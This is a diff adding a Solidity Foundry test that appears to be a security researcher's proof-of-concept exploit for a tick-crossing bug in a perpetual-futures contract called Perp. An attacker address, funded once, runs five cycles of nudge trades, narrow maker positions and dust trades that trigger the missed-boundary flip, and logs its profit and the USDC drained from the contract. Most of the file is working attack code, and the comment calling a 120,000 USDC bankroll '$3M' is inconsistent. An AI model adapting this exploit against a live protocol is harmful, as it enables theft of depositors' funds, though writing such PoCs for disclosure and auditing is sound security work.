@@ -1,0 +1,250 @@
+// SPDX-License-Identifier: GPL-3.0-or-later
+pragma solidity 0.8.30;
+
+import {Base} from "../UnitBase.sol";
+import {Perp} from "../../src/Perp.sol";
+import {console2} from "forge-std/console2.sol";
+import {SafeTransferLib} from "@solady/src/utils/SafeTransferLib.sol";
+import "../../src/libraries/Constants.sol";
+import "../../src/libraries/Structs.sol";
+import "../../src/libraries/Errors.sol";
+
+/// Capital-honest, repeatability PoC for the crossTicks missed-boundary flip.
+/// Attacker gets ONE fixed bankroll, never re-funded. Tracks min balance (peak capital) and net.
+contract TickXCapital is Base {
+    using SafeTransferLib for address;
+
+    Perp public perp;
+    uint256 constant TICKS_SLOT = 6;
+
+    address ATK = makeAddr("ATK");
+    address HONEST = makeAddr("HONEST");
+    address MOVER = makeAddr("MOVER");
+
+    uint128 constant BOOK_LIQ = 6_000_000_000_000;
+    uint256 constant BANKROLL = 120_000e6; // $3M, dealt ONCE
+
+    uint256 public minBal;
+
+    function setUp() public override {
+        super.setUp();
+        perp = Perp(
+            PERP_FACTORY.createPerp(PERP_OWNER, PERP_NAME, PERP_SYMBOL, PERP_TOKEN_URI, modules, EMA_WINDOW, PERP_SALT)
+        );
+    }
+
+    function fund(address who, uint256 amt) internal {
+        deal(USDC, who, USDC.balanceOf(who) + amt);
+        vm.prank(who);
+        USDC.safeApprove(address(perp), type(uint256).max);
+    }
+
+    function mark() internal {
+        uint256 b = USDC.balanceOf(ATK);
+        if (b < minBal) minBal = b;
+    }
+
+    function tickOpp(int24 tick) internal view returns (int256) {
+        return int256(uint256(vm.load(address(perp), keccak256(abi.encode(int256(tick), TICKS_SLOT)))));
+    }
+
+    function curTick() internal view returns (int24 t) {
+        (t,,,) = perp.poolState();
+    }
+
+    function priceE6() internal view returns (uint256) {
+        (,, uint256 p,) = perp.poolState();
+        return p * 1e6 / Q96;
+    }
+
+    function _openMaker(address who, uint128 margin, int24 lo, int24 hi, uint128 liq) internal returns (uint256) {
+        fund(who, margin);
+        vm.prank(who);
+        return perp.openMaker(
+            OpenMakerParams({
+                holder: who,
+                margin: margin,
+                tickLower: lo,
+                tickUpper: hi,
+                liquidity: liq,
+                maxAmt0In: type(uint256).max,
+                maxAmt1In: type(uint256).max
+            })
+        );
+    }
+
+    function _taker(address who, uint128 margin, int256 perpDelta) internal returns (uint256) {
+        fund(who, margin);
+        vm.prank(who);
+        return perp.openTaker(
+            OpenTakerParams({
+                holder: who,
+                margin: margin,
+                perpDelta: perpDelta,
+                amt1Limit: perpDelta > 0 ? type(uint256).max : 0
+            })
+        );
+    }
+
+    function _atkTaker(uint128 margin, int256 perpDelta) internal returns (uint256 id) {
+        vm.prank(ATK);
+        id = perp.openTaker(
+            OpenTakerParams({
+                holder: ATK,
+                margin: margin,
+                perpDelta: perpDelta,
+                amt1Limit: perpDelta > 0 ? type(uint256).max : 0
+            })
+        );
+        mark();
+    }
+
+    function _closeTaker(address who, uint256 id) internal {
+        Position memory p = perp.positions(id);
+        if (p.delta.amount0() == 0 && p.margin == 0) return;
+        vm.prank(who);
+        perp.adjustTaker(
+            AdjustTakerParams({
+                posId: id,
+                marginDelta: 0,
+                perpDelta: -p.delta.amount0(),
+                amt1Limit: -p.delta.amount0() > 0 ? type(uint256).max : 0
+            })
+        );
+        mark();
+    }
+
+    function _market() internal {
+        _openMaker(HONEST, 400_000_000e6, 32190, 46050, BOOK_LIQ);
+        vm.warp(block.timestamp + 1);
+        _taker(MOVER, 200_000_000e6, 7_500e6);
+        vm.warp(block.timestamp + 1 hours);
+        perp.touch();
+        vm.warp(block.timestamp + 5 days);
+        perp.touch();
+        for (uint256 i; i < 2; i++) {
+            _taker(MOVER, 200_000_000e6, -30_000e6);
+            vm.warp(block.timestamp + 30 minutes);
+            perp.touch();
+        }
+    }
+
+    function probe(int256 mag) external returns (int24) {
+        _taker(address(uint160(0xbeef)), 200_000_000e6, -mag);
+        return curTick();
+    }
+
+    function _findDelta(int24 target) internal returns (int256) {
+        int256 lo = 1;
+        int256 hi = 20_000e6;
+        for (uint256 i = 0; i < 90; i++) {
+            int256 mid = (lo + hi) / 2;
+            uint256 snap = vm.snapshotState();
+            int24 got;
+            try this.probe(mid) returns (int24 t) {
+                got = t;
+            } catch {
+                got = type(int24).max;
+            }
+            vm.revertToState(snap);
+            if (got == target) return -mid;
+            if (got == type(int24).max) hi = mid - 1;
+            else if (got > target) lo = mid + 1;
+            else hi = mid - 1;
+            if (lo > hi) break;
+        }
+        revert("no delta found");
+    }
+
+    uint128 constant ATK_LIQ = 2_000_000_000_000;
+    uint128 constant DUST = 600e6;
+    uint128 constant NUDGE_MARGIN = 20_000e6;
+    uint128 public MAKER_MARGIN = 25_000e6;
+
+    /// one full cycle, self-funded from bankroll only
+    function _cycle(uint256 n) internal {
+        int24 X = ((curTick() / 30) - 1) * 30;
+        int256 nudge = _findDelta(X);
+
+        console2.log("  nudge perps(e6)");
+        console2.logInt(nudge);
+        console2.log("  nudge notional USD(e6)");
+        console2.logInt(-nudge * int256(priceE6()) / 1e6);
+        uint256 nudgeId = _atkTaker(NUDGE_MARGIN, nudge);
+
+        vm.prank(ATK);
+        uint256 atkId = perp.openMaker(
+            OpenMakerParams({
+                holder: ATK,
+                margin: MAKER_MARGIN,
+                tickLower: X,
+                tickUpper: X + 30,
+                liquidity: ATK_LIQ,
+                maxAmt0In: type(uint256).max,
+                maxAmt1In: type(uint256).max
+            })
+        );
+        mark();
+        {
+            Position memory p0 = perp.positions(atkId);
+            (,, uint256 mp,) = perp.poolState();
+            int256 amt0 = -p0.delta.amount0();
+            console2.log("  maker perps deposited(e6)"); console2.logInt(amt0);
+            console2.log("  maker posVal USD(e6)"); console2.logInt(amt0 * int256(mp) / int256(Q96));
+        }
+        int256 oppBefore = tickOpp(X);
+
+        uint256 dustId = _atkTaker(20_000e6, -int256(uint256(DUST)));
+
+        bool flipped = tickOpp(X) != oppBefore;
+
+        vm.prank(ATK);
+        perp.adjustMaker(
+            AdjustMakerParams({
+                posId: atkId,
+                marginDelta: 0,
+                liquidityDelta: -int128(ATK_LIQ),
+                amt0Limit: 0,
+                amt1Limit: 0
+            })
+        );
+        _closeTaker(ATK, atkId);
+        _closeTaker(ATK, dustId);
+        _closeTaker(ATK, nudgeId);
+
+        console2.log("cycle", n);
+        console2.log("  X flipped (false == bug fired)?", flipped);
+        console2.log("  ATK bal now (e6)", USDC.balanceOf(ATK));
+        console2.log("  cum PnL (e6)");
+        console2.logInt(int256(USDC.balanceOf(ATK)) - int256(BANKROLL));
+        console2.log("  perp USDC bal (e6)", USDC.balanceOf(address(perp)));
+        console2.log("  badDebt", perp.solvencyState().badDebt);
+        console2.log("  price e6", priceE6());
+    }
+
+    function test_repeat_cycles() public {
+        _market();
+        deal(USDC, ATK, BANKROLL);
+        minBal = BANKROLL;
+        vm.prank(ATK);
+        USDC.safeApprove(address(perp), type(uint256).max);
+
+        uint256 perpBal0 = USDC.balanceOf(address(perp));
+        console2.log("perp USDC before attack (e6)", perpBal0);
+        console2.log("start price e6", priceE6());
+        console2.log("cuml funding e6/perp");
+        console2.logInt(perp.cumulatives().fundingX96 * 1e6 / int256(Q96));
+
+        for (uint256 i = 1; i <= 5; i++) {
+            _cycle(i);
+        }
+
+        console2.log("=== SUMMARY ===");
+        console2.log("bankroll (e6)", BANKROLL);
+        console2.log("peak capital deployed (e6)", BANKROLL - minBal);
+        console2.log("final net (e6)");
+        console2.logInt(int256(USDC.balanceOf(ATK)) - int256(BANKROLL));
+        console2.log("perp USDC drained (e6)");
+        console2.logInt(int256(perpBal0) - int256(USDC.balanceOf(address(perp))));
+    }
+}
